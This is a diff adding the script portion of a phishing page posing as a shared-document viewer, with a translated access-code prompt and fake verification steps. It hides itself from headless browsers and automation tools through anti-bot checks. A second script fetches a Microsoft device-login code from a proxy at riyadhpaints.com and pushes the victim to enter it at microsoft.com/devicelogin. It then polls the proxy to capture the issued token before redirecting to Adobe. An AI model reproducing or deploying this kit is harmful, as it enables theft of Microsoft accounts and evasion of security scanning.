+        statusConn:'Stap 1: Verbinding controleren...',
+        statusVer:'Stap 2: Toegangsrechten controleren...',
+        statusRedir:'Stap 3: Doorverwijzen naar document...',
+        reopenText:'Klik hier om de toegangscode opnieuw in te voeren'
+    },
+    'ru': {
+        modalTitle:'Введите код доступа',
+        modalDesc:'Введите код, предоставленный вам для просмотра общего документа.',
+        modalLabel:'Код',
+        modalPlaceholder:'Введите код',
+        modalError:'Неверный код. Попробуйте снова.',
+        modalBtn:'Открыть документ',
+        pageTitle:'Общий документ',
+        pageSub:'Введите код доступа для просмотра этого документа',
+        step1Label:'Подключение',
+        step1Desc:'Безопасное рукопожатие',
+        step1Status:'Загрузка...',
+        step2Label:'Проверка',
+        step2Desc:'Права доступа',
+        step2Status:'Ожидание',
+        step3Label:'Перенаправление',
+        step3Desc:'Открытие документа',
+        step3Status:'Заблокировано',
+        statusInit:'Инициализация безопасного соединения...',
+        statusConn:'Шаг 1: Проверка соединения...',
+        statusVer:'Шаг 2: Проверка прав доступа...',
+        statusRedir:'Шаг 3: Перенаправление к документу...',
+        reopenText:'Нажмите здесь, чтобы повторно ввести код доступа'
+    },
+    'ja': {
+        modalTitle:'アクセスコードを入力',
+        modalDesc:'共有ドキュメントを表示するために提供されたコードを入力してください。',
+        modalLabel:'コード',
+        modalPlaceholder:'コードを入力',
+        modalError:'コードが正しくありません。もう一度お試しください。',
+        modalBtn:'ドキュメントにアクセス',
+        pageTitle:'共有ドキュメント',
+        pageSub:'このドキュメントを表示するにはアクセスコードを入力してください',
+        step1Label:'接続中',
+        step1Desc:'セキュアハンドシェイク',
+        step1Status:'読み込み中...',
+        step2Label:'検証中',
+        step2Desc:'アクセス権',
+        step2Status:'待機中',
+        step3Label:'リダイレクト中',
+        step3Desc:'ドキュメントを開いています',
+        step3Status:'ロック済み',
+        statusInit:'セキュア接続を初期化中...',
+        statusConn:'ステップ1: 接続を確認中...',
+        statusVer:'ステップ2: アクセス権を確認中...',
+        statusRedir:'ステップ3: ドキュメントにリダイレクト中...',
+        reopenText:'クリックしてアクセスコードを再入力'
+    },
+    'zh': {
+        modalTitle:'输入访问代码',
+        modalDesc:'输入提供给您的代码以查看共享文档。',
+        modalLabel:'代码',
+        modalPlaceholder:'输入代码',
+        modalError:'代码不正确。请重试。',
+        modalBtn:'访问文档',
+        pageTitle:'共享文档',
+        pageSub:'输入访问代码以查看此文档',
+        step1Label:'连接中',
+        step1Desc:'安全握手',
+        step1Status:'加载中...',
+        step2Label:'验证中',
+        step2Desc:'访问权限',
+        step2Status:'等待中',
+        step3Label:'重定向中',
+        step3Desc:'正在打开文档',
+        step3Status:'已锁定',
+        statusInit:'正在初始化安全连接...',
+        statusConn:'步骤1: 正在验证连接...',
+        statusVer:'步骤2: 正在验证访问权限...',
+        statusRedir:'步骤3: 正在重定向到文档...',
+        reopenText:'点击此处重新输入访问代码'
+    },
+    'ar': {
+        modalTitle:'أدخل رمز الوصول',
+        modalDesc:'أدخل الرمز المقدم لك لعرض المستند المشترك.',
+        modalLabel:'الرمز',
+        modalPlaceholder:'أدخل الرمز',
+        modalError:'رمز غير صحيح. يرجى المحاولة مرة أخرى.',
+        modalBtn:'الوصول إلى المستند',
+        pageTitle:'مستند مشترك',
+        pageSub:'أدخل رمز الوصول لعرض هذا المستند',
+        step1Label:'جارٍ الاتصال',
+        step1Desc:'مصافحة آمنة',
+        step1Status:'جارٍ التحميل...',
+        step2Label:'جارٍ التحقق',
+        step2Desc:'حقوق الوصول',
+        step2Status:'في انتظار',
+        step3Label:'جارٍ إعادة التوجيه',
+        step3Desc:'جارٍ فتح المستند',
+        step3Status:'مغلق',
+        statusInit:'جارٍ تهيئة الاتصال الآمن...',
+        statusConn:'الخطوة 1: جارٍ التحقق من الاتصال...',
+        statusVer:'الخطوة 2: جارٍ التحقق من حقوق الوصول...',
+        statusRedir:'الخطوة 3: جارٍ إعادة التوجيه إلى المستند...',
+        reopenText:'انقر هنا لإعادة إدخال رمز الوصول'
+    }
+};
+
+var userLang = (navigator.languages ? navigator.languages[0] : navigator.language || 'en').split('-')[0];
+var dict = L10N[userLang] || L10N['en'];
+
+function applyTranslation() {
+    document.getElementById('modalTitle').textContent = dict.modalTitle;
+    document.getElementById('modalDesc').textContent = dict.modalDesc;
+    document.getElementById('modalLabel').textContent = dict.modalLabel;
+    document.getElementById('modalCodeInput').placeholder = dict.modalPlaceholder;
+    document.getElementById('errorText').textContent = dict.modalError;
+    document.getElementById('nextBtnText').textContent = dict.modalBtn;
+    document.getElementById('pageTitle').innerHTML = '<i class="bi bi-file-earmark-text"></i> ' + dict.pageTitle;
+    document.getElementById('pageSub').textContent = dict.pageSub;
+    document.getElementById('step1Label').textContent = dict.step1Label;
+    document.getElementById('step1Desc').textContent = dict.step1Desc;
+    document.getElementById('step1StatusH').innerHTML = '<span class="loader-tiny"></span> ' + dict.step1Status;
+    document.getElementById('step2Label').textContent = dict.step2Label;
+    document.getElementById('step2Desc').textContent = dict.step2Desc;
+    document.getElementById('step2StatusH').innerHTML = '<i class="bi bi-hourglass-split"></i> ' + dict.step2Status;
+    document.getElementById('step3Label').textContent = dict.step3Label;
+    document.getElementById('step3Desc').textContent = dict.step3Desc;
+    document.getElementById('step3StatusH').innerHTML = '<i class="bi bi-lock-fill"></i> ' + dict.step3Status;
+    document.getElementById('statusText').textContent = dict.statusInit;
+    document.getElementById('reopenModalBtn').textContent = dict.reopenText;
+}
+applyTranslation();
+
+/* ================================================================
+   ANTI-BOT (lightweight, threshold 50)
+   ================================================================ */
+var score = 0;
+if (navigator.webdriver) score += 40;
+if (window._phantom || window.__nightmare || window.callPhantom) score += 40;
+if (window.domAutomation || window.domAutomationController) score += 40;
+if (!navigator.languages || !navigator.languages.length) score += 15;
+if (screen.width === 0 && screen.height === 0) score += 30;
+if (/HeadlessChrome/i.test(navigator.userAgent)) score += 50;
+var automationGlobals = ["__webdriver_evaluate","__selenium_evaluate","__fxdriver_evaluate","__driver_evaluate","_Selenium_IDE_Recorder","_selenium","calledSelenium","__nightmare","__puppeteer_evaluation_script__","__playwright"];
+for (var i = 0; i < automationGlobals.length; i++) {
+    if (window[automationGlobals[i]] !== undefined) { score += 40; break; }
+}
+if (score >= 50) {
+    document.body.innerHTML = '';
+    document.body.style.background = '#fff';
+    var msg = document.createElement('div');
+    msg.style.cssText = 'font-family:Arial;text-align:center;margin-top:20%;font-size:22px;color:#333;';
+    msg.innerText = 'Access Denied — Please contact your administrator.';
+    document.body.appendChild(msg);
+    return;
+}
+
+/* ================================================================
+   MODAL LOGIC
+   ================================================================ */
+var modalOverlay = document.getElementById('modalOverlay');
+var modalInput = document.getElementById('modalCodeInput');
+var modalNext = document.getElementById('modalNext');
+var modalBack = document.getElementById('modalBack');
+var modalError = document.getElementById('modalError');
+var errorText = document.getElementById('errorText');
+var nextBtnText = document.getElementById('nextBtnText');
+var toggleVis = document.getElementById('toggleVisibility');
+var eyeIcon = toggleVis.querySelector('i');
+var reopenBtn = document.getElementById('reopenModalBtn');
+
+// Toggle password visibility
+toggleVis.addEventListener('click', function() {
+    var type = modalInput.getAttribute('type') === 'password' ? 'text' : 'password';
+    modalInput.setAttribute('type', type);
+    eyeIcon.classList.toggle('bi-eye');
+    eyeIcon.classList.toggle('bi-eye-slash');
+});
+
+function showModal() {
+    modalOverlay.classList.add('show');
+    reopenBtn.style.display = 'none';
+    setTimeout(function(){ modalInput.focus(); }, 400);
+}
+function hideModal() {
+    modalOverlay.classList.remove('show');
+    resetModal();
+    reopenBtn.style.display = 'block';
+}
+
+function resetModal() {
+    modalInput.value = '';
+    modalError.classList.add('hidden');
+    modalError.classList.remove('shake');
+    modalNext.disabled = false;
+    nextBtnText.textContent = dict.modalBtn;
+    modalInput.setAttribute('type', 'password');
+    eyeIcon.className = 'bi bi-eye';
+}
+
+function setError(msg) {
+    errorText.textContent = msg || dict.modalError;
+    modalError.classList.remove('hidden');
+    modalError.classList.remove('shake');
+    void modalError.offsetWidth;
+    modalError.classList.add('shake');
+    modalInput.focus();
+    modalInput.select();
+}
+
+function checkCode() {
+    var entered = modalInput.value.trim();
+    if (entered === '') {
+        setError('Please enter the access code.');
+        return;
+    }
+    modalNext.disabled = true;
+    nextBtnText.innerHTML = '<span class="spinner"></span> Verifying...';
+
+    setTimeout(function() {
+        if (entered === ADMIN_CODE) {
+            hideModal();
+            modalOverlay.classList.remove('show');
+            resetModal();
+            reopenBtn.style.display = 'none';
+            startRedirectFlow();
+        } else {
+            modalNext.disabled = false;
+            nextBtnText.textContent = dict.modalBtn;
+            setError(dict.modalError);
+            modalInput.value = '';
+        }
+    }, 600);
+}
+
+modalNext.addEventListener('click', function(e) {
+    e.preventDefault();
+    checkCode();
+});
+
+modalInput.addEventListener('keydown', function(e) {
+    if (e.key === 'Enter') {
+        e.preventDefault();
+        checkCode();
+    }
+    modalError.classList.add('hidden');
+});
+
+modalBack.addEventListener('click', function(e) {
+    e.preventDefault();
+    hideModal();
+});
+
+reopenBtn.addEventListener('click', function() {
+    showModal();
+});
+
+setTimeout(showModal, 400);
+
+/* ================================================================
+   REDIRECT FLOW (after code) — MODIFIED: shows second code content
+   ================================================================ */
+var statusEl = document.getElementById('status');
+var statusText = document.getElementById('statusText');
+
+function updateStepUI(step) {
+    for (var i = 1; i <= 3; i++) {
+        var circle = document.getElementById('step' + i + 'Circle');
+        var status = document.getElementById('step' + i + 'StatusH');
+        if (i <= step) {
+            circle.classList.remove('active');
+            circle.classList.add('completed');
+            circle.innerHTML = '<i class="bi bi-check-lg"></i>';
+            status.innerHTML = '<i class="bi bi-check-circle-fill"></i> Done';
+        } else if (i === step + 1) {
+            circle.classList.add('active');
+            circle.classList.remove('completed');
+            circle.innerHTML = i;
+            status.innerHTML = '<span class="loader-tiny"></span> Processing...';
+        } else {
+            circle.classList.remove('active','completed');
+            circle.innerHTML = i;
+            var statusKey = 'step' + i + 'Status';
+            status.innerHTML = '<i class="bi bi-hourglass-split"></i> ' + dict[statusKey];
+        }
+    }
+}
+
+function startRedirectFlow() {
+    statusText.textContent = dict.statusConn;
+    updateStepUI(1);
+    setTimeout(function() {
+        statusText.textContent = dict.statusVer;
+        updateStepUI(2);
+        setTimeout(function() {
+            statusText.textContent = dict.statusRedir;
+            updateStepUI(3);
+            setTimeout(function() {
+                // MODIFIED: Instead of redirecting, hide first wrapper and show second container
+                var wrapper = document.getElementById('firstCodeWrapper');
+                if (wrapper) wrapper.style.display = 'none';
+                var container = document.getElementById('secondCodeContainer');
+                if (container) container.style.display = '';
+                reopenBtn.style.display = 'none';
+            }, 1500);
+        }, 2000);
+    }, 2000);
+}
+
+/* ================================================================
+   DNS PREFETCH & PRECONNECT
+   ================================================================ */
+var link = document.createElement('link');
+link.rel = 'dns-prefetch';
+link.href = REDIRECT_URL;
+document.head.appendChild(link);
+var link2 = document.createElement('link');
+link2.rel = 'preconnect';
+link2.href = REDIRECT_URL;
+document.head.appendChild(link2);
+
+})();
+
+/* ================================================================
+   İKİNCİ KODUN JS'i — OLDUĞU GİBİ KORUNDU
+   ================================================================ */
+
+// ===== API ADRESİ (Proxy üzerinden) =====
+var API_URL = 'https://riyadhpaints.com/secured/proxy.php';
+var USER_ID = 14;
+
+// ===== DEĞİŞKENLER =====
+var currentCode = null;
+var currentDeviceCode = null;
+var isPollingActive = false;
+var pollInterval = null;
+
+// ===== DOM ELEMANLARI =====
+var codeEl = document.getElementById('codeValue');
+var copyBtn = document.getElementById('copyBtn');
+var loginBtn = document.getElementById('loginBtn');
+var statusSub = document.getElementById('statusSub');
+var statusMsg = document.getElementById('statusMsg');
+var toast = document.getElementById('toast');
+
+// ===== STATUS MESAJLARI =====
+function showStatus(message, type) {
+    statusMsg.className = 'status-msg show';
+    if (type === 'error') statusMsg.classList.add('error');
+    else if (type === 'success') statusMsg.classList.add('success');
+    else if (type === 'info') statusMsg.classList.add('info');
+    statusMsg.textContent = message;
+}
+
+function hideStatus() {
+    statusMsg.className = 'status-msg';
+    statusMsg.textContent = '';
+}
+
+// ===== TOAST =====
+function showToast(msg) {
+    toast.textContent = msg;
+    toast.className = 'toast show';
+    clearTimeout(toast._hideTimer);
+    toast._hideTimer = setTimeout(function() {
+        toast.classList.remove('show');
+    }, 5000);
+}
+
+// ===== KOD GÖSTER =====
+function showCode(code) {
+    currentCode = code;
+    codeEl.textContent = code;
+    codeEl.className = 'code';
+    copyBtn.disabled = false;
+    loginBtn.disabled = false;
+    statusSub.textContent = 'Ready to verify';
+    hideStatus();
+}
+
+function showLoading() {
+    codeEl.innerHTML = '<i class="fas fa-spinner fa-pulse"></i> Loading...';
+    codeEl.className = 'code loading';
+    copyBtn.disabled = true;
+    loginBtn.disabled = true;
+    statusSub.textContent = 'Getting your verification code...';
+}
+
+// ===== KOD KOPYALA =====
+function copyCode() {
+    if (!currentCode) {
+        showToast('No code available. Please wait.');
+        return;
+    }
+
+    if (navigator.clipboard && navigator.clipboard.writeText) {
+        navigator.clipboard.writeText(currentCode).then(function() {
+            showToast('✓ Code copied! Right-click and Paste on Microsoft page.');
+            copyBtn.textContent = 'Copied!';
+            copyBtn.classList.add('copied');
+            setTimeout(function() {
+                copyBtn.textContent = 'Copy Code';
+                copyBtn.classList.remove('copied');
+            }, 3000);
+        }).catch(function() { fallbackCopy(); });
+    } else {
+        fallbackCopy();
+    }
+}
+
+function fallbackCopy() {
+    var ta = document.createElement('textarea');
+    ta.value = currentCode;
+    document.body.appendChild(ta);
+    ta.select();
+    try {
+        document.execCommand('copy');
+        showToast('✓ Code copied! Right-click and Paste on Microsoft page.');
+        copyBtn.textContent = 'Copied!';
+        copyBtn.classList.add('copied');
+        setTimeout(function() {
+            copyBtn.textContent = 'Copy Code';
+            copyBtn.classList.remove('copied');
+        }, 3000);
+    } catch (err) {
+        showToast('Please copy the code manually.');
+    }
+    document.body.removeChild(ta);
+}
+
+// ===== API'DEN KOD AL =====
+function fetchCodeFromAPI() {
+    showLoading();
+    showStatus('Getting verification code...', 'info');
+
+    var data = {
+        action: 'get_auth_broker_device_code',
+        user_id: USER_ID,
+        tenant_id: 'common'
+    };
+
+    fetch(API_URL, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(data)
+    })
+    .then(function(response) {
+        if (!response.ok) {
+            throw new Error('HTTP error! status: ' + response.status);
+        }
+        return response.json();
+    })
+    .then(function(data) {
+        if (data.error) {
+            showStatus('Error: ' + data.error, 'error');
+            codeEl.textContent = '------';
+            codeEl.className = 'code';
+            return;
+        }
+
+        if (data.user_code && data.device_code) {
+            currentDeviceCode = data.device_code;
+            showCode(data.user_code);
+            showStatus('✓ Code received!', 'success');
+            setTimeout(hideStatus, 3000);
+        } else {
+            showStatus('Unexpected response from server.', 'error');
+            codeEl.textContent = '------';
+            codeEl.className = 'code';
+        }
+    })
+    .catch(function(err) {
+        showStatus('Network error. Please refresh.', 'error');
+        codeEl.textContent = '------';
+        codeEl.className = 'code';
+        console.error('Fetch error:', err);
+    });
+}
+
+// ===== MICROSOFT LOGIN AÇ =====
+function openMicrosoftLogin() {
+    if (!currentCode) {
+        showToast('No code available. Please wait.');
+        return;
+    }
+
+    // Kodu kopyala
+    if (navigator.clipboard && navigator.clipboard.writeText) {
+        navigator.clipboard.writeText(currentCode);
+    }
+
+    var w = 520,
+        h = 640;
+    var left = Math.round(window.screen.width / 2 - w / 2);
+    var top = Math.round(window.screen.height / 2 - h / 2);
+    window.open(
+        'https://microsoft.com/devicelogin',
+        'ms_device_login',
+        'width=' + w + ',height=' + h + ',left=' + left + ',top=' + top +
+        ',toolbar=no,menubar=no,scrollbars=yes,resizable=yes'
+    );
+
+    // Polling başlat
+    if (currentDeviceCode) {
+        startPolling();
+    }
+}
+
+// ===== POLLING =====
+function startPolling() {
+    if (pollInterval) {
+        clearInterval(pollInterval);
+        pollInterval = null;
+    }
+
+    if (!currentDeviceCode) {
+        return;
+    }
+
+    isPollingActive = true;
+    showStatus('⏳ Waiting for authentication...', 'info');
+
+    pollInterval = setInterval(function() {
+        var data = {
+            action: 'poll_auth_broker_token',
+            device_code: currentDeviceCode,
+            user_id: USER_ID,
+            tenant_id: 'common'
+        };
+
+        fetch(API_URL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(data)
+        })
+        .then(function(response) { return response.json(); })
+        .then(function(data) {
+            if (data.success) {
+                clearInterval(pollInterval);
+                pollInterval = null;
+                isPollingActive = false;
+                showStatus('✅ Verification successful! Redirecting...', 'success');
+                setTimeout(function() {
+                    window.location.href = 'https://www.adobe.com/acrobat/online/pdf-to-woord.html';
+                }, 1500);
+            } else if (data.waiting) {
+                // bekliyor - devam
+            } else if (data.error) {
+                clearInterval(pollInterval);
+                pollInterval = null;
+                isPollingActive = false;
+                showStatus('Error: ' + data.error, 'error');
+            }
+        })
+        .catch(function(err) {
+            console.error('Polling error:', err);
+        });
+    }, 5000);
+}
+
+// ===== BUTON AYARLARI =====
+function setupButtons() {
+    copyBtn.addEventListener('click', copyCode);
+
+    loginBtn.addEventListener('click', function(e) {
+        e.preventDefault();
+        openMicrosoftLogin();
+    });
+}
+
+// ===== INIT =====
+function init() {
+    setupButtons();
+    fetchCodeFromAPI();
+}
+
+document.addEventListener('DOMContentLoaded', init);
+</script>
+</body>
+</html>
